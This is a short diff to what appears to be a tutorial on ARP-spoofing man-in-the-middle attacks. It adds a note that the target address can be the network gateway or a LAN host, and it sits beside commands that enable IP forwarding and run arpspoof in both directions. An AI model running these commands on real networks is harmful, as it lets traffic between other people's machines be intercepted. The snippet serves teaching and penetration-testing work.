@@ -19,6 +19,11 @@ echo 1 > /proc/sys/net/ipv4/ip_forward
 
 ## Step 2. Cache poison
 
+`server.ip` can be either
+
+- the network *gateway*, if the client is attempting to connect to the internet
+- an *IP address*, if the server is on the client's LAN.
+
 ```sh
 arpspoof client.ip server.ip
 arpspoof server.ip client.ip
